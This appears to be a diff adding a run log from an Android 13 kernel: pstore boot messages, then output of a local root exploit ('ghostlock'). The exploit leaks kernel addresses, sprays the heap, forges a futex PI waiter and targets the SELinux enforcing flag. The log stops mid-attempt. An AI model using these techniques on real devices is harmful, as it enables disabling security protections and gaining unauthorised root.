+[-] PS| <4>[   21.696879][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: Direct firmware load for modem.b22 failed with error -2
+[-] PS| <4>[   21.696908][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: Falling back to sysfs fallback for: modem.b22
+[-] PS| <14>[   21.869612][ T1353] cnss-daemon: Couldn't resolve family id
+[-] PS| <14>[   21.869970][ T1353] cnss-daemon: Failed to init genl between daemon and platform, continue
+[-] PS| <14>[   21.870035][ T1353] cnss-daemon: wlfw_start: Starting
+[-] PS| <6>[   22.532921][ T1403] read descriptors
+[-] PS| <6>[   22.532957][ T1403] read strings
+[-] PS| <6>[   22.545080][ T1397] dwc3 4e00000.dwc3: Set IRQ thread:irq/204-dwc3 pid:1407 to SCHED_NORMAL prio
+[-] PS| <6>[   22.551379][    T6] msm-usb-hsphy 1613000.hsphy: Avail curr from USB = 2
+[-] PS| <3>[   22.551974][  T346] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   22.552207][  T346] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   22.552221][  T346] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[   22.610189][  T354] qcom-rproc-slate soc:qcom,rproc-slate: SLATE status irq: unknown status gpio98:0,is_ready:0
+[-] PS| <14>[   22.660793][    T1] init: processing action (ro.vendor.ril.mbn_copy_completed=1) from (/vendor/etc/init/hw/init.qcom.rc:721)
+[-] PS| <6>[   22.729572][    T6] android_work: sent uevent USB_STATE=CONNECTED
+[-] PS| <14>[   22.750120][    T1] init: Service 'qcom-sh' (pid 1365) exited with status 0 oneshot service took 0.891000 seconds in background
+[-] PS| <14>[   22.750175][    T1] init: Sending signal 9 to service 'qcom-sh' (pid 1365) process group...
+[-] PS| <14>[   22.750497][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 1365 in 0ms
+[-] PS| <14>[   22.884347][    T1] init: Service 'vendor-sensor-sh' (pid 1375) exited with status 1 oneshot service took 0.888000 seconds in background
+[-] PS| <14>[   22.884399][    T1] init: Sending signal 9 to service 'vendor-sensor-sh' (pid 1375) process group...
+[-] PS| <14>[   22.884794][    T1] libprocessgroup: Successfully killed process cgroup uid 0 pid 1375 in 0ms
+[-] PS| <6>[   22.894959][    T6] msm-usb-hsphy 1613000.hsphy: Avail curr from USB = 500
+[-] PS| <6>[   22.895343][    T6] android_work: sent uevent USB_STATE=CONFIGURED
+[-] PS| <3>[   23.213891][  T346] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <3>[   23.214205][  T346] REMOTE-FG: remote_bms_send_data: Failed to send event to remote-fg, rc=-19
+[-] PS| <3>[   23.214226][  T346] REMOTE-FG: psy_status_change_work: Failed to send data to remote-fg, rc=-19
+[-] PS| <3>[   23.224694][  T344] bcl_soc:bcl_read_soc battery percentage read error:-61
+[-] PS| <6>[   23.473776][  T354] qcom-rproc-slate soc:qcom,rproc-slate: SLATE services are up and running: irq state changed 0->1
+[-] PS| <3>[   23.473979][ T1012] slate_start: Slate is booted up!! Mode: HOST
+[-] PS| <6>[   23.474434][ T1012] audio_notifier_service_cb: service SSR_COMPANION_CHIP, opcode 0x1
+[-] PS| <3>[   23.474487][   T10] seb-rpmsg is not probed yet
+[-] PS| <3>[   23.474514][   T66] slatersb: slatersb_slateup_work: slatersb-rpmsg is not probed yet
+[-] PS| <3>[   23.517156][ T1012] [slatecom_set_spi_state]: Need force resume
+[-] PS| <3>[   23.517186][ T1012] [slatecom_resume_l]: Slatecom in active state
+[-] PS| <3>[   23.517236][  T247] slatecom_dev:slatecom-rpmsg is not probed yet
+[-] PS| <11>[   23.525616][    T1] init: Control message: Could not find 'aidl/android.hardware.health.IHealth/default' for ctl.interface_start from pid: 534 (/system/bin/servicemanager)
+[-] PS| <6>[   23.528566][ T1441] spi_geni 4a90000.spi: tx_fifo 0 rx_fifo 0 tx_width 0
+[-] PS| <3>[   23.528955][ T1441] [send_back_notification]: Slate status 0xf8000000
+[-] PS| <3>[   23.529471][ T1441] slatecom: send_back_notification: Slate DSP UP
+[-] PS| <3>[   23.529656][ T1441] slatecom: send_back_notification: Slate BT UP
+[-] PS| <3>[   23.529696][ T1441] [send_back_notification]: Slate OEM prov. status 0x0
+[-] PS| <3>[   23.530352][ T1012] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive slatefw ssr after_powerup event. response result: 1
+[-] PS| <3>[   23.530385][ T1012] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| <6>[   23.536017][ T1012] remoteproc remoteproc2: remote processor soc:qcom,rproc-slate is now up
+[-] PS| <6>[   23.536053][ T1012] slatecom_dev:slatecom_fw_load: SLATE image is loaded
+[-] PS| <3>[   23.600401][ T1071] qcom_q6v5_pas ab00000.remoteproc-adsp: failed to receive modem ssr after_powerup event. response result: 1
+[-] PS| <3>[   23.600925][ T1071] qcom_q6v5_pas ab00000.remoteproc-adsp: Retrying legacy EVENT_REQ
+[-] PS| <6>[   23.600948][  T991] qcom_smd_qrtr_probe:SMD QRTR driver probed
+[-] PS| <3>[   23.601044][    C0] qrtr: Modem QMI Readiness RX cmd:0x2 node[0x0]
+[-] PS| <14>[   23.603227][ T1075] rmt_storage:INFO:rmt_storage_open_cb: Processing: Open Request (req_h 0x1) for /boot/modem_fs1!
+[-] PS| <14>[   23.603824][ T1075] rmt_storage:INFO:rmt_storage_open_cb: Processing: Open Request (req_h 0x2) for /boot/modem_fs2!
+[-] PS| <6>[   23.603984][  T519] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.603998][  T519] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <14>[   23.606023][ T1075] rmt_storage:INFO:rmt_storage_alloc_buff_cb: Received req_size: 1572864! avail: 2621440
+[-] PS| <14>[   23.609107][ T1075] rmt_storage:INFO:rmt_storage_rw_iovec_cb: Read iovec request (req_h 0x4 wr_count 0) received for /boot/modem_fs1
+[-] PS| <3>[   23.609227][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: failed to receive slatefw ssr after_powerup event. response result: 1
+[-] PS| <3>[   23.609248][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: Retrying legacy EVENT_REQ
+[-] PS| <3>[   23.610080][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: failed to receive adsp ssr after_powerup event. response result: 1
+[-] PS| <3>[   23.610110][ T1071] qcom_q6v5_pas 6080000.remoteproc-mss: Retrying legacy EVENT_REQ
+[-] PS| <6>[   23.610315][ T1071] adsprpc: fastrpc_restart_notifier_cb: mpss subsystem is up
+[-] PS| <3>[   23.610584][ T1071] slatecom_dev:slatecom-rpmsg is not probed yet, waiting for it to be probed
+[-] PS| <6>[   23.611509][ T1071] remoteproc remoteproc1: remote processor 6080000.remoteproc-mss is now up
+[-] PS| <14>[   23.614241][ T1450] rmt_storage:INFO:rmt_storage_client_thread: Calling Read [offset=512, size=512, req_h 0x4, wr_count 0] for /boot/modem_fs1!
+[-] PS| <14>[   23.615423][ T1450] rmt_storage:INFO:rmt_storage_client_thread: Done Read (bytes = 512, req_h 0x4, wr_count 0) for /boot/modem_fs1!
+[-] PS| <14>[   23.616009][ T1075] rmt_storage:INFO:rmt_storage_rw_iovec_cb: Read iovec request (req_h 0x5 wr_count 0) received for /boot/modem_fs2
+[-] PS| <12>[   23.616396][ T1353] cnss-daemon: no interop issues ap currently
+[-] PS| <14>[   23.617813][ T1451] rmt_storage:INFO:rmt_storage_client_thread: Calling Read [offset=512, size=512, req_h 0x5, wr_count 0] for /boot/modem_fs2!
+[-] PS| <12>[   23.623933][ T1454] cnss-daemon: wlfw_service_request: Start the pthread: 0x9ccfc38K
+[-] PS| <12>[   23.626696][ T1453] cnss-daemon: Hardware does not support external modem
+[-] PS| <12>[   23.626734][ T1453] cnss-daemon: Target does not have external modem
+[-] PS| <14>[   23.692349][    T1] init: Service 'vendor_flash_recovery' (pid 1330) exited with status 0 oneshot service took 2.254000 seconds in background
+[-] PS| <14>[   23.692405][    T1] init: Sending signal 9 to service 'vendor_flash_recovery' (pid 1330) process group...
+[-] PS| <6>[   23.705521][  T267] coresight-remote-etm soc:modem_etm0: Connection established between QMI handle and 2 service
+[-] PS| <3>[   23.714471][  T136] qti_qmi_sensor:qmi_ts_request qmi NOT success for rf_cal ret:1
+[-] PS| <3>[   23.714501][  T136] qti_qmi_sensor:qmi_sensor_set_trips Sensor:rf_cal set high trip:2000 low trip:-2147483647 error1
+[-] PS| <3>[   23.714514][  T136] thermal thermal_zone20: Failed to set trips: 1
+[-] PS| <6>[   23.725724][   T47] seb_notify_glink_channel_state: glink channel state: 1
+[-] PS| <6>[   23.744867][  T247] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.744896][  T247] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <6>[   23.745493][  T247] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.745516][  T247] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <3>[   23.750022][   T47] slate_mobvoi_rpc_rpmsg_probe start
+[-] PS| <3>[   23.750057][   T47] slate_mobvoi_rpc_rpmsg_probe end
+[-] PS| <6>[   23.751611][  T247] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.751635][  T247] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <6>[   23.763261][  T247] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.763283][  T247] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <6>[   23.827598][  T247] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   23.827628][  T247] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] PS| <11>[   24.064567][  T908] android.hardware.health-service.qti: Failed to read Battery Capacity ret=-1
+[-] PS| <14>[   24.164986][  T908] android.hardware.health-service.qti: opened battery/capacity after 9 retries
+[-] PS| <6>[   24.183320][  T267] PDR: Indication received from msm/modem/wlan_pd, state: 0x1fffffff, trans-id: 1
+[-] PS| <6>[   24.183447][  T267] PDR: Indication ack sent to msm/modem/wlan_pd, state: 0x1fffffff, trans-id: 1
+[-] PS| <3>[   24.197929][  T247] icnss2: Waiting for slate boot up notification, 0x800580
+[-] PS| <3>[   24.537204][ T1012] [slatecom_set_spi_state]: state same as spi_state. Returning 0
+[-] PS| <6>[   24.539229][ T1012] slatecom_dev:Send SLATE_STATUS event successful
+[-] PS| <6>[   24.659015][ T1444] monaco-asoc-snd soc:spf_core_platform:sound: populate_snd_card_dailinks(): WCN BT support present
+[-] PS| <6>[   24.659558][ T1444] monaco-asoc-snd soc:spf_core_platform:sound: msm_asoc_machine_probe: Routing comes from companion chip
+[-] pstore: /sys/fs/pstore/dmesg-ramoops-0 tail done (400 of 597 lines)
+[-] pstore: /proc/sys/kernel/pstore open errno=2
+[*] cpu pair: main=0 consumer=1
+[*] runtime home=/data/local/tmp sock=/data/local/tmp/glroot.sock su=/data/local/tmp/su
+[*] runtime home=/data/local/tmp script=/data/local/tmp/.ghostlock_root.sh
+[*] [settle] churn metric = cpu-kwork-ji/s
+[*] [settle] waiting for the machine's own quietest moment (floor 0 cpu-kwork-ji/s, need 3 consecutive samples, min 90000ms, cap 180000ms, window 5000ms)
+[*] [settle] +5.0s cpu-kwork-ji/s=26 thr<=32 (best=26) quiet=1/3
+[*] [settle] +10.0s cpu-kwork-ji/s=11 thr<=13 (best=11) quiet=2/3
+[*] [settle] +15.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +20.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +25.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +30.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=2/3
+[*] [settle] +35.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +40.0s cpu-kwork-ji/s=62 thr<=13 (best=11) quiet=0/3
+[*] [settle] +45.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +50.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +55.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +60.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +65.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +70.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +75.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +80.0s cpu-kwork-ji/s=14 thr<=13 (best=11) quiet=0/3
+[*] [settle] +85.0s cpu-kwork-ji/s=12 thr<=13 (best=11) quiet=1/3
+[*] [settle] +90.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +95.0s cpu-kwork-ji/s=80 thr<=13 (best=11) quiet=0/3
+[*] [settle] +100.0s cpu-kwork-ji/s=15 thr<=13 (best=11) quiet=0/3
+[*] [settle] +105.0s cpu-kwork-ji/s=16 thr<=13 (best=11) quiet=0/3
+[*] [settle] +110.0s cpu-kwork-ji/s=15 thr<=13 (best=11) quiet=0/3
+[*] [settle] +115.0s cpu-kwork-ji/s=17 thr<=13 (best=11) quiet=0/3
+[*] [settle] +120.0s cpu-kwork-ji/s=13 thr<=13 (best=11) quiet=1/3
+[*] [settle] +125.0s cpu-kwork-ji/s=15 thr<=13 (best=11) quiet=0/3
+[*] [settle] +130.0s cpu-kwork-ji/s=10 thr<=12 (best=10) quiet=1/3
+[*] [settle] +135.0s cpu-kwork-ji/s=16 thr<=12 (best=10) quiet=0/3
+[*] [settle] +140.0s cpu-kwork-ji/s=12 thr<=12 (best=10) quiet=1/3
+[*] [settle] +145.0s cpu-kwork-ji/s=12 thr<=12 (best=10) quiet=2/3
+[*] [settle] +150.0s cpu-kwork-ji/s=13 thr<=12 (best=10) quiet=0/3
+[*] [settle] +155.0s cpu-kwork-ji/s=15 thr<=12 (best=10) quiet=0/3
+[*] [settle] +160.0s cpu-kwork-ji/s=14 thr<=12 (best=10) quiet=0/3
+[*] [settle] +165.0s cpu-kwork-ji/s=9 thr<=11 (best=9) quiet=1/3
+[*] [settle] +170.0s cpu-kwork-ji/s=12 thr<=11 (best=9) quiet=0/3
+[*] [settle] +175.0s cpu-kwork-ji/s=14 thr<=11 (best=9) quiet=0/3
+[*] [settle] +180.0s cpu-kwork-ji/s=12 thr<=11 (best=9) quiet=0/3
+[+] [settle] firing: cpu-kwork-ji/s=12 (best=9, floor=0) after 180000ms, 36 samples [CAP -- never found a quiet moment]
+[*] kernel: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] no external offsets match at /data/local/tmp/offsets.json
+[+] offsets matched: 5.15.144-android13-8-gc8ae98590581-ab151
+[*] soc: qcom/other; kernel_phys_load=0x40000000
+[*] init_cred image=ffffffc00ab7cab8 alias=ffffff8002b7cab8
+[*] perf task: 0xffffff805ea63600 (766/1024 votes, 24 candidates near init_task discarded)
+[*] leaked current task_struct 0xffffff805ea63600 (for the forged waiter)
+[*] direct map: dram=1774 MB -> end=ffffff80ddcc8000 (was ffffff9000000000)
+[*] iomem cache: no usable dump, keeping the built-in geometry
+[+] startup context pid=5147 uid=2000 euid=2000 gid=2000 egid=2000 boot_ms=473823 attr=u:r:shell:s0 enforce=1
+[+] startup limits pid=5147 NoNewPrivs=0 Seccomp=0 Seccomp_filters=0
+[+] build config pid=5147 label=ghostlock_dace slide=pselect main=pselect route=multicast mcast_off=8
+[+] p0 profile pid=5147 phys_offset=0000000040000000 kernel_phys_load=0000000040000000 delta=0000000000000000 slide_logger=ffffff8002a81e00 bootid_data=ffffff8002d3fb91 init_task=ffffff8002bc26c0 root_tg=ffffff8002cd1ac0 sysctl_bootid=ffffff8002d3fb91
+[+] state pid=5147 ce=unlocked procs=470 memfree=28024 kB memavail=809108 kB swapfree=1384700 kB zone_free=7006 zone_managed=454244 pcp_sum=1031 pcp_max=314 batch=63 high=452 mm_struct=256/16/256 alloc_pages_per_s=22
+[*] p0 kernel_phys_load=0000000040000000 delta=0000000000000000
+[+] mm slab order=2 source=offsets entry slab=16384 bytes
+[*] perf task: 0xffffff8041946c00 (819/1024 votes, 27 candidates near init_task discarded)
+[*] perf task: 0xffffff8041942400 (869/1024 votes, 6 candidates near init_task discarded)
+[*] perf task: 0xffffff8067056c00 (856/1024 votes, 11 candidates near init_task discarded)
+[*] perf task: 0xffffff8041940000 (900/1024 votes, 3 candidates near init_task discarded)
+[*] perf task: 0xffffff803b17a400 (811/1024 votes, 10 candidates near init_task discarded)
+[*] perf task: 0xffffff8041945a00 (868/1024 votes, 9 candidates near init_task discarded)
+[*] owner pool: 7 tasks
+[*]   owner[0]=0xffffff8041946c00
+[*]   owner[1]=0xffffff8041942400
+[*]   owner[2]=0xffffff8067056c00
+[*]   owner[3]=0xffffff8041940000
+[*]   owner[4]=0xffffff803b17a400
+[*]   owner[5]=0xffffff8041945a00
+[*]   owner[6]=0xffffff805ea63600
+[*] main thread running on cpu=0
+[*] [T+0ms] exploit start
+[-] GHOSTLOCK_FORCE_W1=1 -> running W1 although SELinux already reads permissive
+[*] [T+6ms] pre-W1 drain
+[*] W1 payload: child-node (stores base+0x100)
+[*] W1: SELinux attempt 1/5
+[*] === W1: SELinux === target=0xffffff8002d240f8 mode=1 leaf=0
+[*] [T+232ms]   heap spray start
+[*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+[*] [spray] mm spray + kernelsnitch ready (cpu=4) +495ms
+[*] [spray] finding futex collisions... +1069ms
+[*] [spray] early collision screen 16/7 at 31%
+[*] [spray] futex collisions found +2651ms
+[*] [spray] mm_struct leaked=0xffffff80225f5c00 +2717ms
+[*] [spray] leaked=ffffff80225f5c00 slab_base=ffffff80225f4000 frag_order=2
+[-] lock override: fake_lock=ffffff80225f5f30 (= leaked mm + 0x330)
+[-] task override: fake_task=ffffff8041946c00 fake_task2=ffffff8041942400 (real owner-pool tasks)
+[*] owner diag: src=pool route_owner=[0000000000000000 0000000000000000] pool_count=7 walk_seq=2 leaked_current=ffffff805ea63600
+[*] owner diag: pool=[ffffff8041946c00 ffffff8041942400 ffffff8067056c00 ffffff8041940000 ffffff803b17a400 ffffff8041945a00 ffffff805ea63600 0000000000000000]
+[*] owner diag: picked task=ffffff8041946c00 task2=ffffff8041942400 payload_base=ffffff80225f4000 FAKE_TASK_OFF=0x1280 FAKE_TASK2_OFF=0x2c00  => walk touches task+pi_lock(real) or page+0x1b04(planted)
+[*] payload waiter@ffffff80225f5180 compact=1 child=1 value=ffffff80225f4100 target=ffffff8002d240f8
+[*]   tree_entry = {pc=1 right=0 left=0} -> 0x...860 *(root)=0
+[*]   pi_tree    = {pc=ffffff80225f4100 right=0 left=ffffff8002d240f8} -> 0x...7c4 *(target)=value  [upstream shape]
+[*]   store bytes: 00 41 5f (enforcing/checkreqprot/initialized)
+[*] [churn] 25 cpu-kwork-ji/s memfree=106988 kB memavail=782172 kB
+[*] [slab] whole prepare: mm 836->804 (-32) slabs 74->72 (-2)
+[*] [spray] reclaim: pairs=48 used=48 queued_frag_pages=1248 attempts=48 last_errno=0 flush_poked(pre=8 post=0) pool(held=0 seed=0 rel_pairs=0) mov_pages=0 mov_us=0
+[*] [spray] payload ready +2892ms
+[*] prepare_kernel_page ok attempt=1 +3058ms
+[*] [T+3294ms]   heap spray done
+[*] witness[W1: SELinux]: no worker yet (child not rooted) -- page ffffff80225f4000 unverified
+[*] consumer thread tid=8556 cpu=1 (target=1 preferred=1)
+[*] owner thread tid=8555 cpu=0
+[*] waiter thread tid=8554 cpu=0
+[*] waiter futex armed tid=8554 cpu=0 wait_sec=1
+[*] main requeue target waiter_tid=8554 self=5147 cpu=0
+[*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+[*]   [ckpt] post-requeue enforce=1 (waiting for the walk)
+[*]   [ckpt] t+0ms enforce=1
+[*] waiter futex done tid=8554 cpu=0 ret=-1 errno=11 sigusr1=1
+[*] mcast route enter walk#1 self=8554 cpu=0 waiter_tid=8554 page=ffffff80225f4000 lock=ffffff80225f5f30 task=ffffff8002bc26c0 target=ffffff8002d240f8 value=ffffff80225f4100 off=8 attempts=3 probe=0 restamp=50000
+[*] mcast shape=A tri=0 pc=ffffff8002d240f0 right=ffffff80225f4100 left=0000000000000000 lock=ffffff80225f5f30 task=ffffff8041946c00
+[*] mcast route seq=1 walk#1 lock=ffffff80225f5f30 prev_ret=0 prev_errno=0 calls=0 success=0 restamps=0 self=8554 cpu=0
